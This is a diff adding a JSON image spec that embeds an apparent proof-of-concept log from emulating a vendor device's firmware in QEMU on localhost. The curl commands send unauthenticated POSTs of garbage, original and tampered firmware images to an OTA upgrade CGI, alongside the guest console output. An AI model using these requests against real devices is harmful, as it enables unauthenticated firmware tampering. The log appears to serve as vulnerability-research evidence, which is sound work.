@@ -1,0 +1,23 @@
+{
+ "output": "image/4_emulation.png",
+ "lang": "text",
+ "start_line": 1,
+ "hl_lines": [
+  6,
+  16,
+  20,
+  21,
+  22,
+  27,
+  30,
+  32,
+  36,
+  39,
+  41,
+  45,
+  48,
+  50
+ ],
+ "title": "Level 1 - full-system QEMU (qemu-system-arm virt, vendor rootfs): unauthenticated POSTs to /cgi-bin/ota-upgrade-cgi",
+ "code": "# B15-01 full-system QEMU, vendor rootfs, maintenance-key branch (postdetect=1). Host: 127.0.0.1 only.\n$ qemu-system-arm ...   (full argv in poc/evidence/l1_fullsystem_run1/argv.txt)\n   -name B15-01-run1 -M virt,highmem=off -cpu cortex-a15 -m 512 -no-reboot -display none -monitor none -serial stdio -kernel ~/datasets/kernels/arm_virt/ ...\nvm pid 1618848   rcS completed after 9.507 s   tcp/8080 reachable from the host: True\n# guest serial console (inittab shell) before the requests:\ntcp        0      0 0.0.0.0:8080            0.0.0.0:*               LISTEN      116/httpd\nls: /etc/httpd.conf: No such file or directory\nls: /webroot/httpd.conf: No such file or directory\nls: /webroot/.htpasswd: No such file or directory\n# curl lines below omit only the bookkeeping options -m/-o/-D/-w and the scratch directory prefix\n# (full argv of every request: poc/evidence/l1_fullsystem_run1/<name>.curl.txt). No Cookie/Authorization header is sent.\n# --- GET /cgi-bin/webconfig?page=upgrade (maintenance status/upgrade page), no credentials\n$ curl -sS 'http://127.0.0.1:56149/cgi-bin/webconfig?page=upgrade'\nHTTP/1.0 200 OK\n    ... (5563-byte HTML upgrade page; real line from the body:)\n    <form id=\"upgradeForm\" name=\"upgradeForm\" enctype=\"multipart/form-data\" action=\"/cgi-bin/ota-upgrade-cgi?page=upgrade&action=submit\" method=\"post\">\ncurl: http_code=200  bytes=5563  seconds=0.071438\n# --- POST 256 random bytes\n$ curl -sS -H Expect: -F 'filename=@t1_garbage.bin;type=application/octet-stream' 'http://127.0.0.1:56149/cgi-bin/ota-upgrade-cgi?page=upgrade&action=submit'\nHTTP/1.1 200 OK\nbasePacketHeaderCheck the file magic error!\nguest console> OTA started (upgrade) from 192.168.1.2 (null)\nguest console> OTA Error: packetheader error, upgrade faild!\ncurl: http_code=200  bytes=44  seconds=0.029462\n# --- POST vendor image (sha256 85a77416...c92d)\n$ curl -sS -H Expect: -F 'filename=@t2_orig.z;type=application/octet-stream' 'http://127.0.0.1:56149/cgi-bin/ota-upgrade-cgi?page=upgrade&action=submit'\nHTTP/1.1 200 OK\nget_partition_table: parse env error\ncant get partition tables\nguest console> OTA started (upgrade) from 192.168.1.2 (null)\nguest console> OTA Error: error to open: /proc/nand_flash_id\nguest console> OTA Error: Software Upgrade Failed - cannot read partition table...\ncurl: http_code=200  bytes=63  seconds=6.988307\n# --- POST attacker-modified image, CRC32 fields left as shipped\n$ curl -sS -H Expect: -F 'filename=@t3_tampered_stale_crc.z;type=application/octet-stream' 'http://127.0.0.1:56149/cgi-bin/ota-upgrade-cgi?page=upgrade&action=submit'\nHTTP/1.1 200 OK\nget_partition_table: parse env error\ncant get partition tables\nguest console> OTA started (upgrade) from 192.168.1.2 (null)\nguest console> OTA Error: error to open: /proc/nand_flash_id\nguest console> OTA Error: Software Upgrade Failed - cannot read partition table...\ncurl: http_code=200  bytes=63  seconds=7.182091\n# --- POST attacker-modified image, CRC32 fields recomputed\n$ curl -sS -H Expect: -F 'filename=@t4_tampered_restamped.z;type=application/octet-stream' 'http://127.0.0.1:56149/cgi-bin/ota-upgrade-cgi?page=upgrade&action=submit'\nHTTP/1.1 200 OK\nget_partition_table: parse env error\ncant get partition tables\nguest console> OTA started (upgrade) from 192.168.1.2 (null)\nguest console> OTA Error: error to open: /proc/nand_flash_id\nguest console> OTA Error: Software Upgrade Failed - cannot read partition table...\ncurl: http_code=200  bytes=63  seconds=6.993710\n"
+}
